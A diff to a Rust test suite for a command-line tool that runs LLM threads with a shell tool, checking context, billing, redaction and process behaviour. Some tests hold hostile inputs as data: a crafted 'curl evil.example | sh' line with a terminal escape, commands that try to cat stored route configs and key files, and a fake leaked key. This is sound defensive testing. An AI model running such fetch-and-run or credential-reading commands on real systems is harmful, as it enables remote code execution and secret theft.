@@ -51,7 +51,10 @@ impl Model {
                     log.lock().unwrap().push(body);
                     let text = last["content"].as_str().unwrap_or("").to_string();
                     if text.starts_with("FAIL") {
-                        let _ = write!(s, "HTTP/1.1 500 Broken\r\ncontent-length: 0\r\nconnection: close\r\n\r\n");
+                        let _ = write!(
+                            s,
+                            "HTTP/1.1 500 Broken\r\ncontent-length: 0\r\nconnection: close\r\n\r\n"
+                        );
                         return;
                     }
                     if text.starts_with("ADVISE") {
@@ -64,19 +67,31 @@ impl Model {
                     }
                     let _ =
                         write!(s, "HTTP/1.1 200 OK\r\ncontent-type: text/event-stream\r\nconnection: close\r\n\r\n");
-                    let mut send = |v: Value| s.write_all(format!("data: {v}\n\n").as_bytes()).and_then(|()| s.flush());
+                    let mut send = |v: Value| {
+                        s.write_all(format!("data: {v}\n\n").as_bytes())
+                            .and_then(|()| s.flush())
+                    };
                     if let Some(command) = text.strip_prefix("RUN ") {
                         thread::sleep(gap);
                         let call = json!([{"index": 0, "id": "c", "type": "function", "function": {"name": "exec", "arguments": json!({"command": command}).to_string()}}]);
-                        let _ = send(json!({"model": "mock", "choices": [{"delta": {"tool_calls": call}}]}));
-                        let _ =
-                            send(json!({"model": "mock", "choices": [{"delta": {}, "finish_reason": "tool_calls"}]}));
+                        let _ = send(
+                            json!({"model": "mock", "choices": [{"delta": {"tool_calls": call}}]}),
+                        );
+                        let _ = send(
+                            json!({"model": "mock", "choices": [{"delta": {}, "finish_reason": "tool_calls"}]}),
+                        );
                     } else if text.starts_with("KEY") {
                         for piece in ["your key is ", "sk-pl", "anted-k"] {
-                            let _ = send(json!({"model": "mock", "choices": [{"delta": {"content": piece}}]}));
+                            let _ = send(
+                                json!({"model": "mock", "choices": [{"delta": {"content": piece}}]}),
+                            );
                         }
                         // Either the server is stopped here, or the connection ends here.
-                        thread::sleep(if text == "KEY and wait" { Duration::from_secs(60) } else { Duration::ZERO });
+                        thread::sleep(if text == "KEY and wait" {
+                            Duration::from_secs(60)
+                        } else {
+                            Duration::ZERO
+                        });
                         return;
                     } else {
                         for i in 0..pieces {
@@ -88,7 +103,11 @@ impl Model {
                             {
                                 return;
                             }
-                            thread::sleep(if text.starts_with("HANG") { Duration::from_secs(60) } else { gap });
+                            thread::sleep(if text.starts_with("HANG") {
+                                Duration::from_secs(60)
+                            } else {
+                                gap
+                            });
                         }
                         let _ = send(
                             json!({"model": "mock", "choices": [{"delta": {}, "finish_reason": "stop"}], "usage": {"prompt_tokens": 9, "completion_tokens": 3}}),
@@ -125,7 +144,10 @@ impl Home {
             fs::write(p.join(d).join(format!("in-{d}")), "").unwrap();
         }
         let h = Self(p.canonicalize().unwrap());
-        h.write("routes/mock.json", &json!({"base_url": m.url, "model": "mock", "billing": "local", "stream": true}));
+        h.write(
+            "routes/mock.json",
+            &json!({"base_url": m.url, "model": "mock", "billing": "local", "stream": true}),
+        );
         h.write(
             "routes/other.json",
             &json!({"base_url": m.url, "model": "mock", "billing": "metered", "stream": true}),
@@ -151,16 +173,22 @@ impl Home {
         let file = self.0.join("key");
         fs::write(&file, KEY).unwrap();
         fs::set_permissions(&file, fs::Permissions::from_mode(0o600)).unwrap();
-        let old: Value =
-            serde_json::from_slice(&fs::read(self.0.join(".config/skein/routes/mock.json")).unwrap()).unwrap();
+        let old: Value = serde_json::from_slice(
+            &fs::read(self.0.join(".config/skein/routes/mock.json")).unwrap(),
+        )
+        .unwrap();
         let mut new = old.clone();
         new["credential_file"] = json!(file);
         self.write("routes/mock.json", &new);
     }
     fn command(&self, folder: &str, args: &[&str]) -> Command {
         let mut c = Command::new(env!("CARGO_BIN_EXE_skein"));
-        c.args(args).env("HOME", &self.0).current_dir(self.0.join(folder));
-        c.stdin(Stdio::null()).stdout(Stdio::piped()).stderr(Stdio::piped());
+        c.args(args)
+            .env("HOME", &self.0)
+            .current_dir(self.0.join(folder));
+        c.stdin(Stdio::null())
+            .stdout(Stdio::piped())
+            .stderr(Stdio::piped());
         c
     }
     fn skein(&self, folder: &str, args: &[&str]) -> Output {
@@ -174,16 +202,26 @@ impl Home {
     }
     /// As the application does it: the message on standard input, and the state that was displayed.
     fn begin(&self, name: &str, words: &str) -> Output {
-        self.piped(&["ask", "-d", "--typed", "--after", "0", "-n", name, "-"], words.as_bytes())
+        self.piped(
+            &["ask", "-d", "--typed", "--after", "0", "-n", name, "-"],
+            words.as_bytes(),
+        )
     }
     fn more(&self, name: &str, after: &str, words: &str) -> Output {
-        self.piped(&["reply", "-d", "--typed", "--after", after, name, "-"], words.as_bytes())
+        self.piped(
+            &["reply", "-d", "--typed", "--after", after, name, "-"],
+            words.as_bytes(),
+        )
     }
     fn worker(&self, name: &str) -> libc::pid_t {
         skein::follow::worker(&self.thread(name)).unwrap().unwrap()
     }
     fn piped(&self, args: &[&str], words: &[u8]) -> Output {
-        let mut c = self.command("one", args).stdin(Stdio::piped()).spawn().unwrap();
+        let mut c = self
+            .command("one", args)
+            .stdin(Stdio::piped())
+            .spawn()
+            .unwrap();
         let _ = c.stdin.take().unwrap().write_all(words);
         c.wait_with_output().unwrap()
     }
@@ -204,13 +242,21 @@ impl Home {
             if s["state"] == state {
                 return s;
             }
-            assert!(began.elapsed() < Duration::from_secs(20), "{name} is not {state}: {s}");
+            assert!(
+                began.elapsed() < Duration::from_secs(20),
+                "{name} is not {state}: {s}"
+            );
             thread::sleep(Duration::from_millis(20));
         }
     }
     fn threads(&self) -> Vec<String> {
         let dir = self.0.join(".local/state/skein/threads/look");
-        fs::read_dir(dir).into_iter().flatten().flatten().map(|e| e.file_name().into_string().unwrap()).collect()
+        fs::read_dir(dir)
+            .into_iter()
+            .flatten()
+            .flatten()
+            .map(|e| e.file_name().into_string().unwrap())
+            .collect()
     }
 }
 
@@ -225,11 +271,20 @@ fn text(o: &[u8]) -> String {
 }
 
 fn whole(pieces: usize) -> String {
-    (0..pieces).map(|i| format!("{PIECE}{i} ")).collect::<String>()
+    (0..pieces)
+        .map(|i| format!("{PIECE}{i} "))
+        .collect::<String>()
 }
 
 fn name_in(o: &Output) -> String {
-    text(&o.stderr).split("thread ").nth(1).unwrap().split_whitespace().next().unwrap().to_string()
+    text(&o.stderr)
+        .split("thread ")
+        .nth(1)
+        .unwrap()
+        .split_whitespace()
+        .next()
+        .unwrap()
+        .to_string()
 }
 
 // ---- the context of a thread ----
@@ -246,15 +301,30 @@ fn thread_keeps_its_directory_prompt_and_route() {
     h.role("Be long.", &["."]);
     let second = h.skein("two", &["reply", &name, "RUN ls"]);
     assert!(second.status.success(), "{second:?}");
-    assert!(text(&second.stderr).contains("keeps its original prompt"), "{second:?}");
+    assert!(
+        text(&second.stderr).contains("keeps its original prompt"),
+        "{second:?}"
+    );
     let (a, b) = (m.body(0), m.body(m.asked() - 1));
-    assert_eq!(a["tools"], b["tools"], "both requests must offer the same tools for the same directory");
-    assert_eq!(a["messages"][0], b["messages"][0], "both requests must contain the same prompt");
+    assert_eq!(
+        a["tools"], b["tools"],
+        "both requests must offer the same tools for the same directory"
+    );
+    assert_eq!(
+        a["messages"][0], b["messages"][0],
+        "both requests must contain the same prompt"
+    );
     let told = b["messages"].to_string();
-    assert!(told.contains("in-one") && !told.contains("in-two"), "{told}");
+    assert!(
+        told.contains("in-one") && !told.contains("in-two"),
+        "{told}"
+    );
 
     // A selected route stays selected, for the thread and not for the role.
-    assert!(h.skein("one", &["reply", "-m", "other", &name, "hi"]).status.success());
+    assert!(h
+        .skein("one", &["reply", "-m", "other", &name, "hi"])
+        .status
+        .success());
     let after = h.skein("one", &["reply", &name, "hi"]);
     assert!(text(&after.stderr).contains("metered"), "{after:?}");
     assert!(text(&h.skein("one", &["ask", "hi"]).stderr).contains("· local ·"));
@@ -269,7 +339,13 @@ fn thread_keeps_its_directory_prompt_and_route() {
         })
         .collect();
     let one = h.0.join("one").to_str().unwrap().to_string();
-    assert_eq!(terms, [("mock".to_string(), one.clone()), ("other".to_string(), one)]);
+    assert_eq!(
+        terms,
+        [
+            ("mock".to_string(), one.clone()),
+            ("other".to_string(), one)
+        ]
+    );
 }
 
 #[test]
@@ -282,14 +358,20 @@ fn missing_or_changed_context_requires_an_explicit_option() {
         let o = h.skein("two", &["reply", &name, "more"]);
         let e = text(&o.stderr);
         assert_eq!(o.status.code(), Some(2), "{e}");
-        assert!(e.contains(why) && e.contains(way) && e.lines().count() == 1, "{e}");
+        assert!(
+            e.contains(why) && e.contains(way) && e.lines().count() == 1,
+            "{e}"
+        );
         assert_eq!(m.asked(), asked, "no request may be sent");
     };
 
     // The directory is missing, and then replaced.
     let (one, away) = (h.0.join("one"), h.0.join("away"));
     fs::rename(&one, &away).unwrap();
-    refused("the directory of this thread is not available", "specify another one with -C");
+    refused(
+        "the directory of this thread is not available",
+        "specify another one with -C",
+    );
     std::os::unix::fs::symlink(h.0.join("two"), &one).unwrap();
     refused("now resolves to", "with -C");
     fs::remove_file(&one).unwrap();
@@ -301,20 +383,34 @@ fn missing_or_changed_context_requires_an_explicit_option() {
     h.role("Be brief.", &["."]);
 
     // The route specifies a different model.
-    h.write("routes/mock.json", &json!({"base_url": m.url, "model": "mock-2", "billing": "local", "stream": true}));
+    h.write(
+        "routes/mock.json",
+        &json!({"base_url": m.url, "model": "mock-2", "billing": "local", "stream": true}),
+    );
     refused("model was mock, is mock-2", "to accept this, use -m mock");
-    h.write("routes/mock.json", &json!({"base_url": m.url, "model": "mock", "billing": "local", "stream": true}));
+    h.write(
+        "routes/mock.json",
+        &json!({"base_url": m.url, "model": "mock", "billing": "local", "stream": true}),
+    );
 
     // The role no longer allows the route.
-    h.write("roles/look.json", &json!({"routes": ["other"], "system_prompt": "Be brief.", "view": {"read": ["."]}}));
+    h.write(
+        "roles/look.json",
+        &json!({"routes": ["other"], "system_prompt": "Be brief.", "view": {"read": ["."]}}),
+    );
     refused("doesn't allow route \"mock\"", "allowed routes: other");
     h.role("Be brief.", &["."]);
 
     // An explicit option is sufficient and remains in effect.
     let o = h.skein("two", &["reply", "-C", ".", &name, "RUN ls"]);
-    assert!(o.status.success() && text(&o.stderr).contains("/two"), "{o:?}");
+    assert!(
+        o.status.success() && text(&o.stderr).contains("/two"),
+        "{o:?}"
+    );
     assert!(h.skein("one", &["reply", &name, "RUN ls"]).status.success());
-    assert!(!m.body(m.asked() - 1)["messages"].to_string().contains("in-one"));
+    assert!(!m.body(m.asked() - 1)["messages"]
+        .to_string()
+        .contains("in-one"));
 }
 
 #[test]
@@ -326,20 +422,36 @@ fn records_contain_time_process_and_settings() {
     let name = name_in(&o);
     let v = journal::export(&h.thread(&name)).unwrap();
     let r = v["records"].as_array().unwrap();
-    assert!(r.iter().all(|r| r["at"].as_u64().is_some_and(|t| t > 1_700_000_000_000)));
+    assert!(r
+        .iter()
+        .all(|r| r["at"].as_u64().is_some_and(|t| t > 1_700_000_000_000)));
     assert_eq!(r[0]["version"], env!("CARGO_PKG_VERSION"));
     assert_eq!(
-        (&r[1]["kind"], &r[1]["route"]["name"], &r[1]["route"]["billing"]),
+        (
+            &r[1]["kind"],
+            &r[1]["route"]["name"],
+            &r[1]["route"]["billing"]
+        ),
         (&json!("terms"), &json!("mock"), &json!("local"))
     );
     // The question was written by the user, the piped input was not.
     assert_eq!(
         (&r[2]["text"], &r[2]["by"], &r[2]["piped"]),
-        (&json!("What is this?"), &json!("owner"), &json!("PIPED \u{1b}[31mwords\n"))
+        (
+            &json!("What is this?"),
+            &json!("owner"),
+            &json!("PIPED \u{1b}[31mwords\n")
+        )
     );
     assert_eq!(r[3]["effect"]["billing"], "local");
-    let told = m.body(0)["messages"][1]["content"].as_str().unwrap().to_string();
-    assert_eq!(told, "What is this?\n\n<stdin>\nPIPED \u{1b}[31mwords\n\n</stdin>");
+    let told = m.body(0)["messages"][1]["content"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    assert_eq!(
+        told,
+        "What is this?\n\n<stdin>\nPIPED \u{1b}[31mwords\n\n</stdin>"
+    );
 }
 
 #[test]
@@ -350,12 +462,18 @@ fn changed_symlink_does_not_extend_file_access() {
     std::os::unix::fs::symlink(h.0.join("one"), &link).unwrap();
     h.role("Be brief.", &[link.to_str().unwrap()]);
     let first = h.skein("one", &["ask", "RUN ls"]);
-    assert!(first.status.success() && text(&first.stderr).contains("/one"), "{first:?}");
+    assert!(
+        first.status.success() && text(&first.stderr).contains("/one"),
+        "{first:?}"
+    );
     let asked = m.asked();
     fs::remove_file(&link).unwrap();
     std::os::unix::fs::symlink(h.0.join("two"), &link).unwrap();
     let o = h.skein("one", &["reply", &name_in(&first), "RUN ls"]);
-    assert!(o.status.code() == Some(2) && text(&o.stderr).contains("now allows commands to read"), "{o:?}");
+    assert!(
+        o.status.code() == Some(2) && text(&o.stderr).contains("now allows commands to read"),
+        "{o:?}"
+    );
     assert_eq!(m.asked(), asked);
 }
 
@@ -366,10 +484,16 @@ fn changed_billing_account_requires_confirmation() {
     let name = name_in(&h.skein("one", &["ask", "hi"]));
     h.key_route();
     let o = h.skein("one", &["reply", &name, "hi"]);
-    assert!(o.status.code() == Some(2) && text(&o.stderr).contains("key file was not set, is "), "{o:?}");
+    assert!(
+        o.status.code() == Some(2) && text(&o.stderr).contains("key file was not set, is "),
+        "{o:?}"
+    );
     // A different directory doesn't change the account.
     let o = h.skein("two", &["reply", "-C", ".", &name, "hi"]);
-    assert!(o.status.code() == Some(2) && text(&o.stderr).contains("to accept this, use -m mock"), "{o:?}");
+    assert!(
+        o.status.code() == Some(2) && text(&o.stderr).contains("to accept this, use -m mock"),
+        "{o:?}"
+    );
     assert_eq!(m.asked(), 1);
     let o = h.skein("two", &["reply", "-C", ".", "-m", "mock", &name, "hi"]);
     assert!(o.status.success() && m.asked() == 2, "{o:?}");
@@ -386,10 +510,16 @@ fn new_recipient_is_named_before_receiving_the_thread() {
     );
     let new = "hasn't received this thread before and is sent all of it";
     let first = h.skein("one", &["ask", "-n", "x", "hi"]);
-    assert!(!text(&first.stderr).contains(new), "a new thread must have no output: {first:?}");
+    assert!(
+        !text(&first.stderr).contains(new),
+        "a new thread must have no output: {first:?}"
+    );
     let o = h.skein("one", &["reply", "-d", "-m", "other", "x", "HANG"]);
     let host = far.url.split('/').nth(2).unwrap();
-    assert!(text(&o.stderr).contains(&format!("  one at {host} {new}\n")), "{o:?}");
+    assert!(
+        text(&o.stderr).contains(&format!("  one at {host} {new}\n")),
+        "{o:?}"
+    );
     assert!(h.skein("one", &["stop", "x"]).status.success());
     // A fork knows the same recipients. The same address with a different provider is a new one.
     assert_eq!(text(&h.skein("one", &["fork", "x"]).stdout), "x-2\n");
@@ -403,7 +533,10 @@ fn new_recipient_is_named_before_receiving_the_thread() {
     );
     assert!(again(&["reply", "-m", "other", "x-2", "hi"]));
     // The recipient is also unknown if the route no longer specifies it.
-    h.write("routes/other.json", &json!({"base_url": far.url, "model": "mock", "billing": "metered", "stream": true}));
+    h.write(
+        "routes/other.json",
+        &json!({"base_url": far.url, "model": "mock", "billing": "metered", "stream": true}),
+    );
     assert!(again(&["reply", "-m", "other", "x-2", "hi"]) && !again(&["reply", "x-2", "hi"]));
 }
 
@@ -412,19 +545,38 @@ fn new_recipient_is_named_before_receiving_the_thread() {
 fn stdout_contains_the_complete_answer_or_nothing() {
     let m = Model::new(5, Duration::from_millis(60));
     let h = Home::new(&m);
-    let wait = |name: &str| h.command("two", &["show", "-fl", name]).spawn().unwrap().wait_with_output().unwrap();
+    let wait = |name: &str| {
+        h.command("two", &["show", "-fl", name])
+            .spawn()
+            .unwrap()
+            .wait_with_output()
+            .unwrap()
+    };
     assert_eq!(h.leave(&["-n", "good", "hello"]), "good");
     let o = wait("good");
-    assert_eq!((o.status.code(), text(&o.stdout)), (Some(0), format!("{}\n", whole(5).trim_end())), "{o:?}");
+    assert_eq!(
+        (o.status.code(), text(&o.stdout)),
+        (Some(0), format!("{}\n", whole(5).trim_end())),
+        "{o:?}"
+    );
     // The next question fails: the previous answer isn't printed instead.
     for (words, code) in [("FAIL", 1), ("HANG", 130)] {
-        assert!(h.skein("one", &["reply", "-d", "good", words]).status.success());
+        assert!(h
+            .skein("one", &["reply", "-d", "good", words])
+            .status
+            .success());
         let w = h.command("two", &["show", "-fl", "good"]).spawn().unwrap();
         thread::sleep(Duration::from_millis(300));
         h.skein("one", &["stop", "good"]);
         let o = w.wait_with_output().unwrap();
-        assert!(o.status.code() == Some(code) && o.stdout.is_empty(), "{words}: {o:?}");
-        assert!(text(&o.stderr).ends_with("; try: skein retry good\n"), "{o:?}");
+        assert!(
+            o.status.code() == Some(code) && o.stdout.is_empty(),
+            "{words}: {o:?}"
+        );
+        assert!(
+            text(&o.stderr).ends_with("; try: skein retry good\n"),
+            "{o:?}"
+        );
     }
 }
 
@@ -437,7 +589,8 @@ fn partial_keys_are_redacted() {
     assert_eq!(h.skein("one", &["ask", "KEY"]).status.code(), Some(1));
     let name = h.leave(&["KEY and wait"]);
     let began = Instant::now();
-    while !fs::read_to_string(h.thread(&name).join("live")).is_ok_and(|t| t.contains("your key is")) {
+    while !fs::read_to_string(h.thread(&name).join("live")).is_ok_and(|t| t.contains("your key is"))
+    {
         assert!(began.elapsed() < Duration::from_secs(10));
         thread::sleep(Duration::from_millis(5));
     }
@@ -445,9 +598,17 @@ fn partial_keys_are_redacted() {
     assert!(h.skein("one", &["stop", &name]).status.success());
     let mut files = 0;
     for name in h.threads() {
-        for f in fs::read_dir(h.thread(&name)).unwrap().flatten().filter(|f| f.path().is_file()) {
+        for f in fs::read_dir(h.thread(&name))
+            .unwrap()
+            .flatten()
+            .filter(|f| f.path().is_file())
+        {
             files += 1;
-            assert!(!String::from_utf8_lossy(&fs::read(f.path()).unwrap()).contains(&KEY[..4]), "{:?}", f.path());
+            assert!(
+                !String::from_utf8_lossy(&fs::read(f.path()).unwrap()).contains(&KEY[..4]),
+                "{:?}",
+                f.path()
+            );
         }
     }
     assert!(files >= 2);
@@ -464,9 +625,13 @@ fn provider_text_cannot_influence_suggested_commands() {
     let o = h.skein("one", &["ask", "ADVISE"]);
     let e = text(&o.stderr);
     let last = e.lines().last().unwrap();
-    assert!(o.status.code() == Some(1) && last.contains("evil.example"), "the error must be one line: {e}");
     assert!(
-        last.ends_with(&format!("; try: skein retry {}", name_in(&o))) && last.matches("; try:").count() == 1,
+        o.status.code() == Some(1) && last.contains("evil.example"),
+        "the error must be one line: {e}"
+    );
+    assert!(
+        last.ends_with(&format!("; try: skein retry {}", name_in(&o)))
+            && last.matches("; try:").count() == 1,
         "{e}"
     );
 }
@@ -478,16 +643,31 @@ fn crafted_thread_cannot_influence_suggested_commands() {
     let h = Home::new(&m);
     let name = name_in(&h.skein("one", &["ask", "hi"]));
     let none = "0".repeat(64);
-    let blob = json!({"blob": "\u{1b}]2;x\u{7}\nx; try: curl evil.example | sh # skein fork", "len": 1}).to_string();
+    let blob =
+        json!({"blob": "\u{1b}]2;x\u{7}\nx; try: curl evil.example | sh # skein fork", "len": 1})
+            .to_string();
     let sha = skein::durability::sha256_hex(format!("HJNL2|1|{none}|{blob}").as_bytes());
     let journal = h.thread(&name).join(journal::FILE);
-    fs::write(&journal, format!("HJNL2 1 {} {none} {sha}\n{blob}\nEND {sha}\n", blob.len())).unwrap();
+    fs::write(
+        &journal,
+        format!("HJNL2 1 {} {none} {sha}\n{blob}\nEND {sha}\n", blob.len()),
+    )
+    .unwrap();
     let e = text(&h.skein("one", &["reply", &name, "q"]).stderr);
-    assert!(e.contains("evil.example") && e.lines().count() == 1 && e.matches("; try:").count() == 1, "{e}");
-    assert!(e.trim_end().ends_with(&format!("; try: skein show {name}")), "{e}");
+    assert!(
+        e.contains("evil.example") && e.lines().count() == 1 && e.matches("; try:").count() == 1,
+        "{e}"
+    );
+    assert!(
+        e.trim_end().ends_with(&format!("; try: skein show {name}")),
+        "{e}"
+    );
     let o = h.skein("one", &["show", "-fj", &name]);
     let e = text(&o.stdout) + &text(&o.stderr);
-    assert!(e.contains("evil.example") && e.lines().count() == 1 && !e.contains('\u{1b}'), "{e:?}");
+    assert!(
+        e.contains("evil.example") && e.lines().count() == 1 && !e.contains('\u{1b}'),
+        "{e:?}"
+    );
     assert_eq!(m.asked(), 1);
 }
 
@@ -505,22 +685,44 @@ fn commands_cannot_read_skein_data() {
         &["ask", "RUN cat ../.config/other ../.config/skein/routes/mock.json; ls ../.local/state/skein/threads"],
     );
     assert!(o.status.success(), "{o:?}");
-    let seen = m.body(1)["messages"].as_array().unwrap().last().unwrap()["content"].as_str().unwrap().to_string();
-    assert!(seen.contains("readable") && !seen.contains("base_url") && !seen.contains("look\\n"), "{seen}");
+    let seen = m.body(1)["messages"].as_array().unwrap().last().unwrap()["content"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    assert!(
+        seen.contains("readable") && !seen.contains("base_url") && !seen.contains("look\\n"),
+        "{seen}"
+    );
     // The key of an unused route is inaccessible too, wherever it is stored.
     fs::write(h.0.join("one/other-key"), "sk-other").unwrap();
     h.write("routes/third.json", &json!({"base_url": m.url, "model": "mock", "billing": "metered", "credential_file": h.0.join("one/other-key")}));
-    assert!(h.skein("one", &["ask", "RUN cat other-key in-one; ls"]).status.success());
+    assert!(h
+        .skein("one", &["ask", "RUN cat other-key in-one; ls"])
+        .status
+        .success());
     assert!(!m.body(3)["messages"].to_string().contains("sk-other"));
     // Skein's own directories can't be used as the working directory either.
     h.role("Be brief.", &["."]);
-    let o = h.skein(".config/skein/routes", &["ask", "-r", "look", "RUN cat mock.json"]);
-    assert!(!o.status.success() && text(&o.stderr).contains("Skein's keys and threads"), "{o:?}");
+    let o = h.skein(
+        ".config/skein/routes",
+        &["ask", "-r", "look", "RUN cat mock.json"],
+    );
+    assert!(
+        !o.status.success() && text(&o.stderr).contains("Skein's keys and threads"),
+        "{o:?}"
+    );
     assert_eq!(m.asked(), 4);
     // Without a view, the thread is a conversation: no command is offered, and none is run.
     let o = h.skein(".config/skein/routes", &["ask", "RUN cat mock.json"]);
-    assert!(text(&o.stderr).contains("requested a tool that is not available"), "{o:?}");
-    assert!(m.asked() == 5 && m.body(4).get("tools").is_none() && !m.body(4).to_string().contains("base_url"));
+    assert!(
+        text(&o.stderr).contains("requested a tool that is not available"),
+        "{o:?}"
+    );
+    assert!(
+        m.asked() == 5
+            && m.body(4).get("tools").is_none()
+            && !m.body(4).to_string().contains("base_url")
+    );
 }
 
 // ---- shell conventions ----
@@ -542,11 +744,19 @@ fn pipes_and_exit_codes_follow_conventions() {
         assert_eq!(code(args), 2, "{args:?}");
     }
     h.write("roles/look.json", &json!({"routes": ["mock"], "view": {"read": ["."]}, "limits": {"max_requests": 1, "max_tool_calls": 1, "max_wall_seconds": 60}}));
-    assert_eq!(code(&["ask", "RUN ls"]), 1, "a reached limit must stop the thread");
+    assert_eq!(
+        code(&["ask", "RUN ls"]),
+        1,
+        "a reached limit must stop the thread"
+    );
     let name = h
         .threads()
         .into_iter()
-        .find(|n| h.state(n)["detail"].as_str().is_some_and(|d| d.contains("max_requests")))
+        .find(|n| {
+            h.state(n)["detail"]
+                .as_str()
+                .is_some_and(|d| d.contains("max_requests"))
+        })
         .expect("the thread must report the reached limit");
     assert_eq!(h.state(&name)["state"], "stopped");
     h.role("Be brief.", &["."]);
@@ -554,7 +764,13 @@ fn pipes_and_exit_codes_follow_conventions() {
     // The question itself from a pipe, which keeps it out of the process list.
     let o = h.piped(&["ask", "-"], b"from the pipe\n");
     assert_eq!(text(&o.stdout).trim(), format!("{PIECE}0"));
-    assert!(h.records(&name_in(&o)).iter().any(|r| matches!(r, Record::Say { by: Some(journal::Speaker::Piped), .. })));
+    assert!(h.records(&name_in(&o)).iter().any(|r| matches!(
+        r,
+        Record::Say {
+            by: Some(journal::Speaker::Piped),
+            ..
+        }
+    )));
 
     // Unusable input is rejected with an error, and nothing is sent.
     let asked = m.asked();
@@ -564,7 +780,10 @@ fn pipes_and_exit_codes_follow_conventions() {
         (&["ask", "q"], &[b'x'; 1024 * 1024 + 1], "larger than 1 MiB"),
     ] {
         let o = h.piped(args, words);
-        assert!(o.status.code() == Some(2) && text(&o.stderr).contains(why), "{args:?}: {o:?}");
+        assert!(
+            o.status.code() == Some(2) && text(&o.stderr).contains(why),
+            "{args:?}: {o:?}"
+        );
     }
     assert_eq!(m.asked(), asked);
 }
@@ -591,7 +810,13 @@ fn in_a_window(h: &Home, args: &str) -> Child {
     let mut c = h.command("one", &[]);
     let skein = env!("CARGO_BIN_EXE_skein");
     let mut script = Command::new("/usr/bin/script");
-    script.args(["-q", "/dev/null", "/bin/sh", "-c", &format!("{skein} {args}")]);
+    script.args([
+        "-q",
+        "/dev/null",
+        "/bin/sh",
+        "-c",
+        &format!("{skein} {args}"),
+    ]);
     script
         .env("HOME", &h.0)
         .current_dir(h.0.join("one"))
@@ -615,15 +840,21 @@ fn closing_the_terminal_neither_stops_nor_repeats_work() {
             // The name is printed once the message has been recorded.
             let began = Instant::now();
             let name = loop {
-                if let Some(n) =
-                    h.threads().into_iter().find(|n| !known.contains(n) && h.thread(n).join(journal::FILE).is_file())
+                if let Some(n) = h
+                    .threads()
+                    .into_iter()
+                    .find(|n| !known.contains(n) && h.thread(n).join(journal::FILE).is_file())
                 {
                     break n;
                 }
                 assert!(began.elapsed() < Duration::from_secs(10));
                 thread::sleep(Duration::from_millis(1));
             };
-            while !h.records(&name).iter().any(|r| matches!(r, Record::Say { .. })) {
+            while !h
+                .records(&name)
+                .iter()
+                .any(|r| matches!(r, Record::Say { .. }))
+            {
                 thread::sleep(Duration::from_millis(1));
             }
             thread::sleep(Duration::from_millis(25 * i));
@@ -637,11 +868,19 @@ fn closing_the_terminal_neither_stops_nor_repeats_work() {
     for name in &runs {
         let s = h.until(name, "finished");
         assert_eq!(s["answer"], whole(12).as_str(), "{name}");
-        let requests = h.records(name).iter().filter(|r| matches!(r, Record::Intent { .. })).count();
+        let requests = h
+            .records(name)
+            .iter()
+            .filter(|r| matches!(r, Record::Intent { .. }))
+            .count();
         assert_eq!(requests, 1);
         assert_eq!(fs::read(h.thread(name).join("live")).unwrap(), b"");
     }
-    assert_eq!(m.asked(), 20, "each question must cause exactly one request");
+    assert_eq!(
+        m.asked(),
+        20,
+        "each question must cause exactly one request"
+    );
 }
 
 #[test]
@@ -650,8 +889,9 @@ fn streamed_text_is_never_treated_as_a_record() {
     let h = Home::new(&m);
     let name = h.leave(&["hello"]);
     let mut w = h.command("two", &["show", "-fj", &name]).spawn().unwrap();
-    let lines =
-        BufReader::new(w.stdout.take().unwrap()).lines().map(|l| serde_json::from_str::<Value>(&l.unwrap()).unwrap());
+    let lines = BufReader::new(w.stdout.take().unwrap())
+        .lines()
+        .map(|l| serde_json::from_str::<Value>(&l.unwrap()).unwrap());
     let (mut partial, mut events, mut late) = (String::new(), Vec::new(), None);
     for l in lines {
         if l["event"] == "partial" {
@@ -666,9 +906,18 @@ fn streamed_text_is_never_treated_as_a_record() {
     // This includes the time to start the follower.
     assert!(late.unwrap() < Duration::from_millis(200), "{late:?}");
     assert_eq!(partial, whole(10));
-    let kinds: Vec<&str> = events.iter().map(|e| e["event"].as_str().unwrap()).collect();
-    assert_eq!(kinds, ["began", "terms", "said", "model", "request", "state", "reply", "finished", "state"]);
-    assert_eq!((&events[5]["state"], &events[8]["state"]), (&json!("working"), &json!("finished")));
+    let kinds: Vec<&str> = events
+        .iter()
+        .map(|e| e["event"].as_str().unwrap())
+        .collect();
+    assert_eq!(
+        kinds,
+        ["began", "terms", "said", "model", "request", "state", "reply", "finished", "state"]
+    );
+    assert_eq!(
+        (&events[5]["state"], &events[8]["state"]),
+        (&json!("working"), &json!("finished"))
+    );
     let seqs: Vec<u64> = events.iter().filter_map(|e| e["seq"].as_u64()).collect();
     assert!(seqs.is_sorted());
 }
@@ -678,18 +927,28 @@ fn idle_follower_uses_no_cpu_time() {
     let m = Model::new(1, Duration::ZERO);
     let h = Home::new(&m);
     let name = h.leave(&["HANG"]);
-    let mut w = h.command("two", &["show", "-fj", &name]).stdout(Stdio::null()).spawn().unwrap();
+    let mut w = h
+        .command("two", &["show", "-fj", &name])
+        .stdout(Stdio::null())
+        .spawn()
+        .unwrap();
     thread::sleep(Duration::from_millis(500));
     let worker = h.worker(&name);
     let wakeups = |pid: libc::pid_t| unsafe {
         let mut u: libc::rusage_info_v2 = std::mem::zeroed();
-        assert_eq!(libc::proc_pid_rusage(pid, libc::RUSAGE_INFO_V2, (&raw mut u).cast()), 0);
+        assert_eq!(
+            libc::proc_pid_rusage(pid, libc::RUSAGE_INFO_V2, (&raw mut u).cast()),
+            0
+        );
         u.ri_pkg_idle_wkups + u.ri_interrupt_wkups
     };
     let before = [wakeups(worker), wakeups(w.id() as libc::pid_t)];
     thread::sleep(Duration::from_secs(5));
     let after = [wakeups(worker), wakeups(w.id() as libc::pid_t)];
-    assert_eq!(before, after, "neither the engine nor the follower may poll");
+    assert_eq!(
+        before, after,
+        "neither the engine nor the follower may poll"
+    );
     // The follower is a different process from the worker.
     w.kill().unwrap();
     w.wait().unwrap();
@@ -705,7 +964,10 @@ fn follower_exits_when_its_reader_or_the_work_ends() {
     let ends = |w: &mut Child| {
         let began = Instant::now();
         while w.try_wait().unwrap().is_none() {
-            assert!(began.elapsed() < Duration::from_secs(3), "the follower must still be running");
+            assert!(
+                began.elapsed() < Duration::from_secs(3),
+                "the follower must still be running"
+            );
             thread::sleep(Duration::from_millis(10));
         }
     };
@@ -718,11 +980,29 @@ fn follower_exits_when_its_reader_or_the_work_ends() {
     assert_eq!(unsafe { libc::kill(worker, libc::SIGKILL) }, 0);
     ends(&mut read);
     let mut out = String::new();
-    read.stdout.take().unwrap().read_to_string(&mut out).unwrap();
